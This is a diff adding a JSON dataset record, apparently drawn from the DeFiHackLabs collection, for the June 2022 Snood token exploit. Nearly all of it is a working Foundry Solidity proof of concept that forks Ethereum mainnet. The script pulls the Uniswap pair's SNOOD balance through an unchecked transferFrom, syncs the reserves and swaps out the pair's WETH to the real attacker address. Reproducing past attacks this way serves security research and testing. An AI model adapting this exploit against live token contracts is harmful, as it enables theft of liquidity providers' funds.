@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20220601_snood",
+  "slug": "snood_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Snood",
+  "attack_date": "2022-06-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Snood - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface IUNIPAIR is IERC20 {\n    function sync() external;\n\n    function getReserves() external returns (uint112 reserve0, uint112 reserve1, uint32 blockTimestampLast);\n\n    function swap(uint256 amount0Out, uint256 amount1Out, address to, bytes calldata data) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 SNOOD = IERC20(0xD45740aB9ec920bEdBD9BAb2E863519E59731941);\n    IERC20 WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n\n    IUNIPAIR uniLP = IUNIPAIR(0x0F6b0960d2569f505126341085ED7f0342b67DAe);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 14_983_660); //fork mainnet at block 14983660\n    }\n\n    function testExploit() public {\n        // address attacker = vm.addr(1);\n        address attacker = 0x180ea08644b123D8A3f0ECcf2a3b45A582075538;\n        emit log(\"before the attack\");\n        emit log_uint(WETH.balanceOf(attacker));\n        assertTrue(WETH.balanceOf(attacker) == 0);\n\n        uint256 balance = SNOOD.balanceOf(address(uniLP));\n        require(SNOOD.transferFrom(address(uniLP), address(this), balance - 1));\n        uniLP.sync();\n\n        require(SNOOD.transfer(address(uniLP), balance - 1));\n\n        (uint112 a, uint112 b,) = uniLP.getReserves();\n\n        uint256 amount0Out;\n        if (b * 10_000 + (balance - 1) * 9970 == 0) {\n            amount0Out = 0;\n        } else {\n            amount0Out = ((balance - 1) * 9970 * a) / (b * 10_000 + (balance - 1) * 9970);\n        }\n\n        uniLP.swap(amount0Out, 0, attacker, \"\");\n\n        emit log(\"WETH after the attack\");\n        emit log_uint(WETH.balanceOf(attacker));\n\n        assertTrue(WETH.balanceOf(attacker) > 0);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-06/Snood_exp.sol",
+    "is_unlisted": true
+  }
+}
